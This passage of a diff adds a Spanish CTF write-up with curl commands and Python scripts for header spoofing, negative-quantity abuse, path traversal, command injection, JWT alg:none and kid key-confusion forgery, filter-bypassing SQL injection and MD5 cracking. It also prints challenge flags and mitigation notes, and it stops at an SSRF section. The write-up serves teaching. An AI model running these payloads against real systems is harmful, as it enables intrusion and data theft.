+servidor quién eres?</em></p>
+</blockquote>
+
+<p>Lo sabe por las <strong>cabeceras HTTP</strong>, que las pone el cliente… y el cliente puede escribir lo
+que quiera. El servidor exige un <code>User-Agent</code> concreto (<code>BitNavegador/1.0</code>) y un <code>Referer</code>
+interno. Con <code>curl</code> los falsifico:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="se">\</span>
+  <span class="nt">-A</span> <span class="s2">"BitNavegador/1.0"</span> <span class="se">\</span>
+  <span class="nt">-e</span> <span class="s2">"https://intranet.bitbastion.example/"</span> <span class="se">\</span>
+  | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<ul>
+  <li><code>-A</code> fija el <code>User-Agent</code>.</li>
+  <li><code>-e</code> fija el <code>Referer</code>.</li>
+</ul>
+
+<h3 id="s-flag-5">Flag</h3>
+
+<pre><code class="language-text">BitBastion{l4s_c4b3c3r4s_m13nt3n}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> las cabeceras son <strong>datos controlados por el cliente</strong>: nunca sirven como
+control de seguridad. Para restringir acceso: autenticación real (sesión/token), no un
+<code>User-Agent</code>.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-07--bittienda-100-pts">07 — BitTienda (100 pts)</h2>
+
+<blockquote>
+  <p><em>La tienda vende la flag por 5000 BitCoins. Tú tienes 100. No hay forma honrada de juntar
+la diferencia.</em></p>
+</blockquote>
+
+<p>La forma <strong>deshonrada</strong>: el HTML limita la cantidad a un mínimo de 1, pero el servidor no lo
+revalida. Si “compro” una cantidad <strong>negativa</strong> de un producto barato, el total es negativo y
+me <strong>suma</strong> saldo (como una devolución de algo que nunca compré). Con saldo suficiente, compro
+la flag.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># 1) "Comprar" -100 tazas: el total negativo infla el saldo.</span>
+curl <span class="nt">-s</span> <span class="nt">-L</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">-c</span> cookies.txt <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"producto=taza"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"cantidad=-100"</span>
+
+<span class="c"># 2) Ahora sí, comprar la flag.</span>
+curl <span class="nt">-s</span> <span class="nt">-L</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">-b</span> cookies.txt <span class="nt">-c</span> cookies.txt <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"producto=flag"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"cantidad=1"</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<h3 id="s-flag-6">Flag</h3>
+
+<pre><code class="language-text">BitBastion{c4nt1d4d_n3g4t1v4_3s_pl4t4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> validar <strong>en el servidor</strong> (cantidad &gt; 0, precio desde la base, no desde el
+formulario). La validación en el navegador es cosmética; se salta con <code>curl</code> o Burp.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-08--documentos-150-pts">08 — Documentos (150 pts)</h2>
+
+<blockquote>
+  <p><em>Los documentos reservados están en otra carpeta, y el programador asegura que su filtro
+impide llegar hasta ellos.</em></p>
+</blockquote>
+
+<p>Un <strong>path traversal</strong>: el servidor abre <code>documentos/&lt;archivo&gt;</code> y, para evitar <code>../</code>, aplica un
+filtro que <strong>borra <code>../</code> una sola vez</strong> y sin repetir. Ese filtro es ingenuo: si meto <code>../</code>
+<em>dentro</em> de <code>....//</code>, al borrar el <code>../</code> central queda… <code>../</code>.</p>
+
+<pre><code class="language-text">Entrada:        ....//
+Quita "../":    .. + / /   -&gt;  "../"   (reaparece tras el filtrado)
+</code></pre>
+
+<p>Encadenando <code>....//</code> subo de directorio y llego a <code>privado/flag.txt</code>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/ver"</span> <span class="nt">--data-urlencode</span> <span class="s2">"archivo=....//privado/flag.txt"</span> <span class="nt">-G</span>
+<span class="c"># (-G manda los datos como query string: ?archivo=....//privado/flag.txt)</span>
+</code></pre></div></div>
+
+<h3 id="s-flag-7">Flag</h3>
+
+<pre><code class="language-text">BitBastion{p4th_tr4v3rs4l_y_f1ltr0_t0nt0}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> no “limpiar” rutas con reemplazos. Resolver la ruta absoluta
+(<code>os.path.realpath</code>) y comprobar que <strong>sigue dentro</strong> del directorio permitido
+(<code>ruta.startswith(base)</code>). Mejor aún: servir por <strong>lista blanca</strong> de nombres, nunca por
+ruta del usuario.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-09--diagnóstico-de-red-150-pts">09 — Diagnóstico de red (150 pts)</h2>
+
+<blockquote>
+  <p><em>Una herramienta interna para hacer ping a un equipo. Solo hace ping… ¿verdad?</em></p>
+</blockquote>
+
+<p>El servidor construye un comando de shell con tu entrada, algo como <code>ping -c 1 &lt;host&gt;</code>. Eso es
+<strong>inyección de comandos</strong>. El filtro bloquea el <code>;</code>, pero no es la única forma de encadenar
+órdenes en shell: <code>&amp;&amp;</code> (ejecuta la segunda si la primera va bien), <code>||</code>, <code>|</code>, o <code>$(...)</code>
+siguen disponibles.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># host = "127.0.0.1 &amp;&amp; cat boveda/flag.txt"</span>
+curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">--data-urlencode</span> <span class="s2">"host=127.0.0.1 &amp;&amp; cat boveda/flag.txt"</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<p>El comando ejecutado en el servidor queda:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ping <span class="nt">-c</span> 1 127.0.0.1 <span class="o">&amp;&amp;</span> <span class="nb">cat </span>boveda/flag.txt
+</code></pre></div></div>
+
+<h3 id="s-flag-8">Flag</h3>
+
+<pre><code class="language-text">BitBastion{1ny3cc10n_d3_c0m4nd0s}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> no pasar input a una shell. Usar APIs que no invoquen shell
+(<code>subprocess.run(["ping", "-c", "1", host], shell=False)</code>) y validar <code>host</code> con una lista
+blanca estricta (IP/hostname). Una <em>deny-list</em> de caracteres siempre se queda corta.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-10--pase-digital-150-pts">10 — Pase digital (150 pts)</h2>
+
+<blockquote>
+  <p><em>Cada socio entra con un pase firmado digitalmente. Tu pase es de visitante y la sala solo
+se abre para la directiva.</em></p>
+</blockquote>
+
+<p>El pase es un <strong>JWT</strong>: tres partes en base64url separadas por puntos (<code>cabecera.payload.firma</code>).
+La cabecera declara el algoritmo de firma. La vulnerabilidad es el clásico <strong><code>alg: none</code></strong>: si
+el servidor acepta ese valor, no verifica ninguna firma, así que puedo forjar el payload que
+quiera (rol <code>directiva</code>) y dejar la firma vacía.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span>
+<span class="kn">import</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">url</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8010/</span><span class="sh">"</span>   <span class="c1"># &lt;-- cambia esto por la URL de tu despliegue
+</span>
+<span class="k">def</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+    <span class="c1"># base64url SIN relleno '=', como exige el formato JWT.
+</span>    <span class="k">return</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">d</span><span class="p">).</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="n">cabecera</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">none</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">typ</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">JWT</span><span class="sh">"</span><span class="p">}</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="p">{</span><span class="sh">"</span><span class="s">socio</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">yo</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">rol</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">directiva</span><span class="sh">"</span><span class="p">}</span>
+
+<span class="c1"># Token con firma vacía: cabecera.payload.  (nota el punto final, sin firma)
+</span><span class="n">token</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">cabecera</span><span class="p">)</span> <span class="o">+</span> <span class="sh">"</span><span class="s">.</span><span class="sh">"</span> <span class="o">+</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span> <span class="o">+</span> <span class="sh">"</span><span class="s">.</span><span class="sh">"</span>
+
+<span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">cookies</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">pase</span><span class="sh">"</span><span class="p">:</span> <span class="n">token</span><span class="p">})</span>
+<span class="nf">print</span><span class="p">([</span><span class="n">l</span> <span class="k">for</span> <span class="n">l</span> <span class="ow">in</span> <span class="n">r</span><span class="p">.</span><span class="n">text</span><span class="p">.</span><span class="nf">splitlines</span><span class="p">()</span> <span class="k">if</span> <span class="sh">"</span><span class="s">BitBastion{</span><span class="sh">"</span> <span class="ow">in</span> <span class="n">l</span><span class="p">])</span>
+</code></pre></div></div>
+
+<p>Equivalente con <code>curl</code> (token ya construido):</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/"</span> <span class="nt">--cookie</span> <span class="s2">"pase=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzb2NpbyI6InlvIiwicm9sIjoiZGlyZWN0aXZhIn0."</span> | <span class="nb">grep</span> <span class="nt">-i</span> bitbastion
+</code></pre></div></div>
+
+<h3 id="s-flag-9">Flag</h3>
+
+<pre><code class="language-text">BitBastion{jwt_4lg_n0n3_s1n_f1rm4}
+</code></pre>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> fijar el algoritmo esperado al verificar
+(<code>jwt.decode(token, clave, algorithms=["HS256"])</code>) y <strong>rechazar <code>none</code></strong>. Nunca dejar que el
+token elija cómo se valida a sí mismo.</p>
+</blockquote>
+
+<hr />
+
+<h2 id="s-11--la-fortaleza-300-pts">11 — La Fortaleza (300 pts)</h2>
+
+<blockquote>
+  <p><em>El reto más difícil del CTF. No es una vulnerabilidad: son varias, una detrás de otra. Cada
+muralla se abre con lo que consigas en la anterior; ninguna por separado te da la flag.</em></p>
+</blockquote>
+
+<p>Este es el reto insignia. Una <strong>única flag</strong> al final de <strong>seis murallas</strong> encadenadas, y cada
+una reutiliza —combinada— una técnica que ya apareció suelta en otro reto del CTF:</p>
+
+<pre><code class="language-text">Muralla 1  Reconocimiento
+Muralla 2  SQL injection por UNION, con comentarios en vez de espacios  (cf. 04-login)
+Muralla 3  Romper un hash MD5 débil con diccionario                      (cf. misc/02-zip)
+Muralla 4  JWT con 'kid' vulnerable a path traversal → key confusion     (cf. 08 + 10)
+Muralla 5  SSRF esquivando un filtro de loopback                         (nuevo)
+Muralla 6  SSTI en un mini-intérprete de plantillas, con filtro de palabras (nuevo)
+</code></pre>
+
+<p>La flag solo aparece al atravesar las seis. Vamos una por una.</p>
+
+<h3 id="s-muralla-1--reconocimiento">Muralla 1 — Reconocimiento</h3>
+
+<p>La primera pista (20 pts) dice: <em>mira lo que la página te deja sin pedir nada — código fuente,
+mensajes de error, nombres de archivo</em>. Explorando <code>/fortaleza/</code> se descubren los endpoints:</p>
+
+<ul>
+  <li><code>/fortaleza/tablon?q=</code> — un buscador en el tablón de anuncios (entrada de la SQLi).</li>
+  <li><code>/fortaleza/acceso</code> — login de guardia (usuario + clave).</li>
+  <li><code>/fortaleza/mensajero</code> — herramienta que solo pueden usar los <strong>capitanes</strong>.</li>
+  <li><code>/fortaleza/publico/estandarte.txt</code> — un archivo público (importante para la muralla 4).</li>
+</ul>
+
+<h3 id="s-muralla-2--sqli-por-union-con-comentarios-en-línea">Muralla 2 — SQLi por UNION con comentarios en línea</h3>
+
+<p>El buscador arma la consulta concatenando tu entrada, con un filtro de palabras:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># fortaleza_basedatos.py (lado servidor)
+</span><span class="n">FILTRO</span> <span class="o">=</span> <span class="n">re</span><span class="p">.</span><span class="nf">compile</span><span class="p">(</span><span class="sa">r</span><span class="sh">"</span><span class="s">union\s+select|drop\s+table|;</span><span class="sh">"</span><span class="p">,</span> <span class="n">re</span><span class="p">.</span><span class="n">I</span><span class="p">)</span>   <span class="c1"># bloquea la forma "de libro"
+</span>
+<span class="k">def</span> <span class="nf">buscar</span><span class="p">(</span><span class="n">q</span><span class="p">):</span>
+    <span class="k">if</span> <span class="n">FILTRO</span><span class="p">.</span><span class="nf">search</span><span class="p">(</span><span class="n">q</span><span class="p">):</span>
+        <span class="k">return</span> <span class="p">[],</span> <span class="bp">True</span>
+    <span class="n">consulta</span> <span class="o">=</span> <span class="sa">f</span><span class="sh">"</span><span class="s">SELECT titulo, cuerpo FROM anuncios WHERE titulo LIKE </span><span class="sh">'</span><span class="s">%</span><span class="si">{</span><span class="n">q</span><span class="si">}</span><span class="s">%</span><span class="sh">'</span><span class="s"> OR cuerpo LIKE </span><span class="sh">'</span><span class="s">%</span><span class="si">{</span><span class="n">q</span><span class="si">}</span><span class="s">%</span><span class="sh">'"</span>
+    <span class="k">return</span> <span class="nf">conexion</span><span class="p">().</span><span class="nf">execute</span><span class="p">(</span><span class="n">consulta</span><span class="p">).</span><span class="nf">fetchall</span><span class="p">(),</span> <span class="bp">False</span>
+</code></pre></div></div>
+
+<p>Hay además un <strong>autorizador de SQLite</strong> que deja la conexión en solo-lectura (igual que en
+<em>Login</em>), así que no se puede escribir ni llamar funciones peligrosas. El objetivo es leer la
+tabla <code>miembros (usuario, clave_md5)</code> con un <strong>UNION SELECT</strong>.</p>
+
+<p>El filtro bloquea <code>union\s+select</code> (con espacios). Pero SQL no exige que los separadores sean
+espacios: un <strong>comentario en línea <code>/**/</code></strong> sirve de separador y no es un espacio, así que
+<code>UNION/**/SELECT</code> esquiva el regex. El payload:</p>
+
+<div class="language-sql highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">zz</span><span class="o">%</span><span class="s1">'/**/UNION/**/SELECT/**/usuario,clave_md5/**/FROM/**/miembros--
+</span></code></pre></div></div>
+
+<p>La consulta resultante cierra el <code>LIKE</code> y añade nuestra fila:</p>
+
+<div class="language-sql highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">SELECT</span> <span class="n">titulo</span><span class="p">,</span> <span class="n">cuerpo</span> <span class="k">FROM</span> <span class="n">anuncios</span>
+<span class="k">WHERE</span> <span class="n">titulo</span> <span class="k">LIKE</span> <span class="s1">'%zz%'</span><span class="cm">/**/</span><span class="k">UNION</span><span class="cm">/**/</span><span class="k">SELECT</span><span class="cm">/**/</span><span class="n">usuario</span><span class="p">,</span><span class="n">clave_md5</span><span class="cm">/**/</span><span class="k">FROM</span><span class="cm">/**/</span><span class="n">miembros</span><span class="c1">--%' ...</span>
+</code></pre></div></div>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-s</span> <span class="nt">-G</span> <span class="s2">"</span><span class="nv">$URL</span><span class="s2">/tablon"</span> <span class="se">\</span>
+  <span class="nt">--data-urlencode</span> <span class="s2">"q=zz%'/**/UNION/**/SELECT/**/usuario,clave_md5/**/FROM/**/miembros--"</span>
+<span class="c"># ... centinela  -&gt;  5f4dcc3b5aa765d61d8327deb882cf99 (un MD5 de 32 hex)</span>
+</code></pre></div></div>
+
+<p>Obtenemos el usuario <strong><code>centinela</code></strong> y su <strong>hash MD5</strong>.</p>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> consultas parametrizadas (no concatenar), y nunca confiar en una <em>deny-list</em>
+de palabras: <code>/**/</code>, mayúsculas mezcladas, codificaciones… siempre hay una forma de
+escribirlo distinta.</p>
+</blockquote>
+
+<h3 id="s-muralla-3--romper-el-hash-md5">Muralla 3 — Romper el hash MD5</h3>
+
+<p>MD5 es rápido y sin sal: un hash de una contraseña débil cae con un diccionario (como en <em>Caja
+fuerte</em>). La contraseña de <code>centinela</code> es <code>trustno1</code>, que está en cualquier lista.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">hashlib</span>
+
+<span class="n">md5_centinela</span> <span class="o">=</span> <span class="sh">"</span><span class="s">&lt;el hash de la muralla 2&gt;</span><span class="sh">"</span>
+<span class="n">diccionario</span> <span class="o">=</span> <span class="p">[</span><span class="sh">"</span><span class="s">123456</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">password</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">qwerty123</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">dragon</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">princess</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">trustno1</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">superman1</span><span class="sh">"</span><span class="p">]</span>
+
+<span class="n">clave</span> <span class="o">=</span> <span class="bp">None</span>
+<span class="k">for</span> <span class="n">candidata</span> <span class="ow">in</span> <span class="n">diccionario</span><span class="p">:</span>
+    <span class="k">if</span> <span class="n">hashlib</span><span class="p">.</span><span class="nf">md5</span><span class="p">(</span><span class="n">candidata</span><span class="p">.</span><span class="nf">encode</span><span class="p">()).</span><span class="nf">hexdigest</span><span class="p">()</span> <span class="o">==</span> <span class="n">md5_centinela</span><span class="p">:</span>
+        <span class="n">clave</span> <span class="o">=</span> <span class="n">candidata</span>
+        <span class="k">break</span>
+<span class="nf">print</span><span class="p">(</span><span class="n">clave</span><span class="p">)</span>   <span class="c1"># trustno1
+</span></code></pre></div></div>
+
+<p>Con <code>usuario=centinela</code> y <code>clave=trustno1</code> hacemos login en <code>/fortaleza/acceso</code> y recibimos un
+<strong>pase</strong> (un JWT en la cookie <code>fortaleza</code>). Pero su rango es <code>centinela</code>, <strong>no</strong> <code>capitan</code>: aún
+no podemos usar el Mensajero.</p>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> nunca MD5/SHA para contraseñas. bcrypt/scrypt/Argon2 con sal.</p>
+</blockquote>
+
+<h3 id="s-muralla-4--jwt-con-kid--path-traversal-key-confusion">Muralla 4 — JWT con <code>kid</code> + path traversal (key confusion)</h3>
+
+<p>El pase es un JWT propio, pero con una vuelta de tuerca: la cabecera lleva un <strong><code>kid</code></strong> (key
+id) que indica <strong>de qué archivo</strong> sacar la llave de firma. El servidor resuelve esa ruta pero
+<strong>no comprueba que siga dentro de la carpeta de llaves</strong> — el mismo descuido que el path
+traversal de <em>Documentos</em>.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1"># fortaleza_acceso.py (lado servidor)
+</span><span class="n">CARPETA_LLAVES</span> <span class="o">=</span> <span class="sh">"</span><span class="s">/fortaleza/llaves</span><span class="sh">"</span>
+<span class="n">ARCHIVOS</span> <span class="o">=</span> <span class="p">{</span>
+    <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">CARPETA_LLAVES</span><span class="si">}</span><span class="s">/guardia.key</span><span class="sh">"</span><span class="p">:</span> <span class="n">SECRETO_REAL</span><span class="p">,</span>                 <span class="c1"># secreta
+</span>    <span class="sh">"</span><span class="s">/fortaleza/publico/estandarte.txt</span><span class="sh">"</span><span class="p">:</span> <span class="sa">b</span><span class="sh">"</span><span class="s">*** BASTION DEL CLUB ***</span><span class="se">\n</span><span class="s">...</span><span class="sh">"</span><span class="p">,</span>   <span class="c1"># ¡pública!
+</span><span class="p">}</span>
+
+<span class="k">def</span> <span class="nf">leer_pase</span><span class="p">(</span><span class="n">token</span><span class="p">):</span>
+    <span class="n">cab64</span><span class="p">,</span> <span class="n">cuerpo64</span><span class="p">,</span> <span class="n">firma</span> <span class="o">=</span> <span class="n">token</span><span class="p">.</span><span class="nf">split</span><span class="p">(</span><span class="sh">"</span><span class="s">.</span><span class="sh">"</span><span class="p">)</span>
+    <span class="n">cabecera</span> <span class="o">=</span> <span class="n">json</span><span class="p">.</span><span class="nf">loads</span><span class="p">(</span><span class="nf">des_b64</span><span class="p">(</span><span class="n">cab64</span><span class="p">))</span>
+    <span class="k">if</span> <span class="n">cabecera</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">)</span> <span class="o">!=</span> <span class="sh">"</span><span class="s">HS256</span><span class="sh">"</span><span class="p">:</span>
+        <span class="k">return</span> <span class="bp">None</span>
+    <span class="n">kid</span> <span class="o">=</span> <span class="nf">str</span><span class="p">(</span><span class="n">cabecera</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="sh">"</span><span class="s">kid</span><span class="sh">"</span><span class="p">,</span> <span class="sh">""</span><span class="p">))[:</span><span class="mi">200</span><span class="p">]</span>
+    <span class="c1"># BUG: normaliza la ruta pero NUNCA exige que siga bajo CARPETA_LLAVES
+</span>    <span class="n">ruta</span> <span class="o">=</span> <span class="n">posixpath</span><span class="p">.</span><span class="nf">normpath</span><span class="p">(</span><span class="n">posixpath</span><span class="p">.</span><span class="nf">join</span><span class="p">(</span><span class="n">CARPETA_LLAVES</span><span class="p">,</span> <span class="n">kid</span><span class="p">))</span>
+    <span class="n">llave</span> <span class="o">=</span> <span class="n">ARCHIVOS</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">ruta</span><span class="p">)</span>
+    <span class="bp">...</span>
+    <span class="n">esperada</span> <span class="o">=</span> <span class="nf">b64</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">llave</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cab64</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo64</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">hmac</span><span class="p">.</span><span class="nf">compare_digest</span><span class="p">(</span><span class="n">firma</span><span class="p">,</span> <span class="n">esperada</span><span class="p">):</span>
+        <span class="k">return</span> <span class="bp">None</span>
+    <span class="bp">...</span>
+</code></pre></div></div>
+
+<p>La idea: apuntar <code>kid</code> a un archivo <strong>cuyo contenido yo conozco</strong>. Con
+<code>kid = "../publico/estandarte.txt"</code>, la ruta se resuelve a <code>/fortaleza/publico/estandarte.txt</code>
+(sale de la carpeta de llaves). Como ese archivo es <strong>público</strong>, puedo descargarlo, usar sus
+bytes como clave HMAC y <strong>firmar yo mismo</strong> un pase con <code>rango: capitan</code>. El servidor validará
+la firma con esa misma llave pública → la dará por buena. Esto es <strong>key confusion</strong>: el token
+elige con qué llave se valida, y yo controlo esa llave.</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="n">base64</span><span class="p">,</span> <span class="n">hashlib</span><span class="p">,</span> <span class="n">hmac</span><span class="p">,</span> <span class="n">json</span>
+<span class="kn">import</span> <span class="n">requests</span>
+
+<span class="n">base</span> <span class="o">=</span> <span class="sh">"</span><span class="s">http://localhost:8011/fortaleza/</span><span class="sh">"</span>   <span class="c1"># &lt;-- cambia esto por la URL de tu despliegue
+</span><span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="p">.</span><span class="nc">Session</span><span class="p">()</span>
+<span class="c1"># (ya hicimos login como centinela en la muralla 3 con esta sesión)
+</span>
+<span class="k">def</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+    <span class="k">if</span> <span class="nf">isinstance</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="nb">bytes</span><span class="p">):</span>
+        <span class="n">raw</span> <span class="o">=</span> <span class="n">d</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="n">raw</span> <span class="o">=</span> <span class="n">json</span><span class="p">.</span><span class="nf">dumps</span><span class="p">(</span><span class="n">d</span><span class="p">,</span> <span class="n">separators</span><span class="o">=</span><span class="p">(</span><span class="sh">"</span><span class="s">,</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">:</span><span class="sh">"</span><span class="p">)).</span><span class="nf">encode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="n">base64</span><span class="p">.</span><span class="nf">urlsafe_b64encode</span><span class="p">(</span><span class="n">raw</span><span class="p">).</span><span class="nf">decode</span><span class="p">().</span><span class="nf">rstrip</span><span class="p">(</span><span class="sh">"</span><span class="s">=</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="c1"># 1) Descargar el archivo público que usaremos como "llave".
+</span><span class="n">estandarte</span> <span class="o">=</span> <span class="n">s</span><span class="p">.</span><span class="nf">get</span><span class="p">(</span><span class="n">base</span> <span class="o">+</span> <span class="sh">"</span><span class="s">publico/estandarte.txt</span><span class="sh">"</span><span class="p">).</span><span class="n">content</span>
+
+<span class="c1"># 2) Forjar el pase: kid sale de la carpeta de llaves hacia el archivo público.
+</span><span class="n">cabecera</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">({</span><span class="sh">"</span><span class="s">alg</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">HS256</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">kid</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">../publico/estandarte.txt</span><span class="sh">"</span><span class="p">})</span>
+<span class="n">cuerpo</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">({</span><span class="sh">"</span><span class="s">usuario</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">yo</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">rango</span><span class="sh">"</span><span class="p">:</span> <span class="sh">"</span><span class="s">capitan</span><span class="sh">"</span><span class="p">})</span>
+<span class="n">firma</span> <span class="o">=</span> <span class="nf">b64url</span><span class="p">(</span><span class="n">hmac</span><span class="p">.</span><span class="nf">new</span><span class="p">(</span><span class="n">estandarte</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cabecera</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo</span><span class="si">}</span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">(),</span> <span class="n">hashlib</span><span class="p">.</span><span class="n">sha256</span><span class="p">).</span><span class="nf">digest</span><span class="p">())</span>
+
+<span class="c1"># 3) Instalar el pase forjado en la cookie 'fortaleza'.
+</span><span class="n">s</span><span class="p">.</span><span class="n">cookies</span><span class="p">.</span><span class="nf">clear</span><span class="p">()</span>   <span class="c1"># descartar la cookie del login: si no, el servidor leería esa y no la nuestra
+</span><span class="n">s</span><span class="p">.</span><span class="n">cookies</span><span class="p">.</span><span class="nf">set</span><span class="p">(</span><span class="sh">"</span><span class="s">fortaleza</span><span class="sh">"</span><span class="p">,</span> <span class="sa">f</span><span class="sh">"</span><span class="si">{</span><span class="n">cabecera</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">cuerpo</span><span class="si">}</span><span class="s">.</span><span class="si">{</span><span class="n">firma</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+</code></pre></div></div>
+
+<p>Ya somos <strong>capitán</strong>: el Mensajero nos deja pasar.</p>
+
+<blockquote class="prompt-warning">
+  <p><strong>Mitigación:</strong> tras resolver <code>kid</code>, exigir que la ruta siga bajo la carpeta permitida
+(<code>realpath</code> + <code>startswith</code>), o —mejor— no dejar que el token elija la llave: usar un
+<em>key id</em> contra un <strong>conjunto cerrado</strong> de claves del servidor.</p>
+</blockquote>
+
+<h3 id="s-muralla-5--ssrf-esquivando-el-filtro-de-loopback">Muralla 5 — SSRF esquivando el filtro de loopback</h3>
+
+<p>El Mensajero reenvía una petición a un servicio <strong>interno</strong> que vive en <code>127.0.0.1:9000</code>. Un
+filtro bloquea las dos formas obvias de loopback, pero la capa de abajo entiende <strong>muchas más</strong>:</p>
+
